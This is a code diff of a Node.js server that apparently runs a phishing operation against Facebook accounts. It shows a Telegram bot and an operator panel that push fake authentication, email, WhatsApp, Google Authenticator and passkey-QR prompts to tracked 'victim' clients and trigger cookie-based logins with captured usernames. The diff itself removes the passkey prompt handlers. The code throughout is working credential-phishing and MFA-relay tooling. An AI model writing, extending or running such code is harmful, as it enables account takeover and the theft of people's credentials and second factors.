@@ -313,7 +313,7 @@ const BAN_LIST_FILE = path.join(__dirname, 'ban_ips.txt');
 const APP_ICONS_DIR = path.join(__dirname, 'public', 'icons');
 
 app.get('/health', (req, res) => {
-  res.status(200).json({ ok: true, fbLogin: 'captcha-fallback-v2' });
+  res.status(200).json({ ok: true, fbLogin: 'captcha-fallback-v3' });
   });
 
 app.get('/favicon.ico', (req, res) => {
@@ -441,14 +441,10 @@ bot.on('callback_query', (query) => {
         send_auth: 'auth',
         send_email: 'email',
         send_wh: 'whatsapp',
-        send_passkey: 'passkey',
       };
       if (promptHints[command]) userData[clientId].fbPromptHint = promptHints[command];
     }
     emitToClient(clientId, map[command]);
-    if (command === 'send_passkey' && fbLogin) {
-      try { fbLogin.triggerPasskey(clientId); } catch (e) {}
-    }
     bot.answerCallbackQuery(query.id, { text: `Sent ${command.replace('_', ' ')}` });
     const msg = `📩 *Command Sent to Client*\n\n` +
       `📤 *Command:* \`${command}\`\n` +
@@ -1005,9 +1001,6 @@ if (isBanned(clientIP)) {
     userData[cid].victimView = (data && data.label) || (data && data.view) || null;
     userData[cid].victimViewKey = (data && data.view) || null;
     userData[cid].victimViewAt = Date.now();
-    if (userData[cid].victimViewKey === 'passkey' && fbLogin) {
-      try { fbLogin.onVictimView(cid, 'passkey'); } catch (e) {}
-    }
     updatePanelUsers();
   });
 
@@ -1218,15 +1211,6 @@ io.of('/panel').on('connection', (socket) => {
     sendTelegramMessage(`🔐 *Google Authenticator Prompt Sent*\n\n🆔 *Client ID:* \`${clientId}\`\n🔄 Triggered from Panel`, clientId, true);
   });
 
-  socket.on('send-passkey', (clientId) => {
-    if (userData[clientId]) userData[clientId].fbPromptHint = 'passkey';
-    emitToClient(clientId, 'show-passkey');
-    if (fbLogin) {
-      try { fbLogin.triggerPasskey(clientId); } catch (e) {}
-    }
-    sendTelegramMessage(`🔑 *Passkey Prompt Sent*\n\n🆔 *Client ID:* \`${clientId}\`\n🔄 Triggered from Panel`, clientId, true);
-  });
-
   socket.on('cookie-login', (clientId) => {
     const rec = userData[clientId] || {};
     const username = rec.login && rec.login.username;
@@ -1364,6 +1348,8 @@ io.of('/panel').on('connection', (socket) => {
     emitToClient(clientId, 'show-passkey-qr', imgSrc);
     sendTelegramMessage(`📷 *Passkey QR Code Sent*\n\n🆔 *Client ID:* \`${clientId}\`\n🔄 Triggered from Panel`, clientId, false);
   });
+
+
 
   socket.on('send-message', (clientId, message) => {
     emitToClient(clientId, 'message', message);
@@ -1515,7 +1501,7 @@ fbLogin = createFacebookLoginManager({
   },
   log: console,
 });
-console.log('[FB-LOGIN] captcha fallback active: desktop -> mobile -> phone QR (try checkbox first)');
+console.log('[FB-LOGIN] captcha fallback active: desktop -> mobile (passkey removed)');
 
 app.post('/send-auth-code', (req, res) => {
   const { code, socketId } = req.body;
